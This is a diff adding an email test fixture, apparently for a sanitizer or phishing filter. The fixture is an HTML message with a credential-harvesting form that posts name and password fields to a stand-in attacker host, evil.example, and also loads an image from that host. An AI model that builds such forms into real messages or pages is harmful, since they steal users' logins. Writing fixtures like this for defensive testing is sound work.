@@ -1,0 +1,15 @@
+From: Test Sender <sender@example.org>
+To: family@example.net
+Subject: Fixture 06
+MIME-Version: 1.0
+Content-Type: text/html; charset=utf-8
+
+<p>MARKER-06 Please sign in to continue.</p>
+<form action="https://evil.example/login" method="post">
+  <label>Name <input type="text" name="u"></label>
+  <input type="password" name="p">
+  <textarea name="t">stolen</textarea>
+  <select name="s"><option>one</option></select>
+  <button type="submit" formaction="https://evil.example/other">Verify</button>
+  <input type="image" src="https://evil.example/i.png">
+</form>
